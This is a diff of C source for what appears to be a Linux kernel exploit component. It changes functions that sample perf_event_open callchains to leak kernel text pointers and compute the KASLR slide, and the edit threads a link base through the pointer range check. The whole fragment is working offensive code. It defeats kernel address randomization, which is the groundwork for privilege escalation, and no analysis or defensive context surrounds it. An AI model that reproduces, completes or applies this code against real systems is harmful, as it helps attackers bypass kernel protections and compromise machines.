@@ -62,8 +62,8 @@ static int gl_read_tracepoint_id(const char *name) {
     return 0;
 }
 
-static inline int gl_is_kernel_text_ptr(uint64_t v) {
-    return v >= GL_SLIDE_TEXT_LOW && v < GL_SLIDE_TEXT_HIGH;
+static inline int gl_is_kernel_text_ptr(uint64_t v, uint64_t base) {
+    return v >= base && v < GL_KPTR_HIGH;
 }
 
 static int gl_perf_open_sampler(const char **strategy) {
@@ -135,7 +135,7 @@ static int gl_perf_open_sampler(const char **strategy) {
     return (int)syscall(__NR_perf_event_open, &a, 0, -1, -1, 0ul);
 }
 
-static uint64_t gl_perf_leak_text_start(void) {
+static uint64_t gl_perf_leak_text_start(uint64_t base) {
     const char *strategy = "none";
     int fd = gl_perf_open_sampler(&strategy);
     if (fd < 0) {
@@ -189,7 +189,7 @@ static uint64_t gl_perf_leak_text_start(void) {
         for (int c = 0; c < 24 && s->cc[c]; c++)
             all[ac++] = s->cc[c];
         for (int i = 0; i < ac && kcount < GL_SLIDE_MAX_SAMPLES; i++)
-            if (gl_is_kernel_text_ptr(all[i]))
+            if (gl_is_kernel_text_ptr(all[i], base))
                 kaddrs[kcount++] = all[i];
     }
     if (kcount == 0) {
@@ -241,8 +241,8 @@ static uint64_t gl_perf_leak_text_start(void) {
 }
 
 static uint64_t gl_leak_kaslr_slide(uint64_t link_base) {
-    uint64_t text_start = gl_perf_leak_text_start();
-    if (!gl_is_kernel_text_ptr(text_start))
+    uint64_t text_start = gl_perf_leak_text_start(link_base);
+    if (!gl_is_kernel_text_ptr(text_start, link_base))
         return GL_SLIDE_BAD;
     uint64_t align = ((uint64_t)1 << GL_SLIDE_BUCKET_SHIFT) - 1;
     uint64_t runtime_base = (text_start & ~align) + (link_base & align);
